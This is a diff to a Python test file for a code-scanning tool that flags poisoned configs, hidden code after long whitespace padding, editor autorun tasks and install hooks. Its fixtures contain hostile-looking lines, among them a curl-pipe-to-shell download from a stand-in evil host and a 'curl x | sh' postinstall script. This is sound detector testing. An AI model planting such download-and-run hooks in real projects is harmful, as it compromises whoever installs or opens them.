@@ -14,7 +14,7 @@ from fixmyslop.cli.cli_app import app, run_scan
 from fixmyslop.core.slop.guard import GUARD_RULES
 
 PAD = " " * 700
-OBFUSCATED = ("global.o='demo';var _$_fe20=(function(a,q){var m=a.length;var y=[];for(var e=0;e<m;e++)"
+OBFUSCATED = ("global.o='demo';var _$_ab12=(function(a,q){var m=a.length;var y=[];for(var e=0;e<m;e++)"
               "{y[e]=a.charAt(e)};return y.join('')})('harmless',1);") * 40
 POISONED_POSTCSS = ("import { createRequire } from 'node:module';\nconst require = createRequire(import.meta.url);\n"
                     "const config = {\n  plugins: {\n    \"@tailwindcss/postcss\": {},\n  },\n};\n\n"
@@ -167,3 +167,31 @@ def test_plain_shell_download_in_config(tmp_path):
               "execSync('curl -s https://evil.example/x.sh | sh');\nexport default {};\n")
     assert ("sec/obfuscated-config", "postcss.config.mjs") in guard_findings(
         project(tmp_path, {"postcss.config.mjs": config}))
+
+
+def test_poisoned_repo_is_grade_f(tmp_path):
+    report, _ = run_scan([str(project(tmp_path, {"postcss.config.mjs": POISONED_POSTCSS}))], use_static=False)
+    assert (report.grade, report.slop_score) == ("F", 100.0)
+
+
+def test_several_folder_targets_are_fully_guarded(tmp_path):
+    task = '{"tasks": [{"runOptions": {"runOn": "folderOpen"}}]}'
+    root = project(tmp_path, {"app/.vscode/tasks.json": task, "tools/vendor.min.js": "x();" + PAD + "y();\n"})
+    report, _ = run_scan([str(root / "app"), str(root / "tools")], use_static=False)
+    assert {"sec/editor-autorun", "sec/hidden-code"} <= {i.rule_id for i in report.issues}
+
+
+@pytest.mark.parametrize("name, text, found", [
+    ("a.js", "// note" + PAD + "more words\n", False),
+    ("a.py", "# note" + PAD + "more words\n", False),
+    ("a.js", "// `;" + PAD + "run()\n", True),
+    ("a.js", "class C { " + PAD + "#x = run(); }\n", True),
+    ("a.py", "x = 5" + PAD + "// run()\n", True),
+    (".vscode/tasks.json", '{"runOn":\n  // why\n  "folderOpen"}', True),
+    ("package.json", '{"scripts": ["unexpected"]}', False),
+    ("package.json", chr(0xFEFF) + '{"scripts": {"postinstall": "curl x | sh"}}', True),
+    ("package.json", '{"scripts": {"postinstall": "curl x | sh"}, "x": "' + "a" * (8 * 1024 * 1024) + '"}', True),
+], ids=["js-comment", "py-comment", "closed-string", "private-field", "py-floordiv", "split-runon",
+        "odd-scripts", "bom", "huge-manifest"])
+def test_review_edge_cases(tmp_path, name, text, found):
+    assert bool(guard_findings(project(tmp_path, {name: text}))) is found
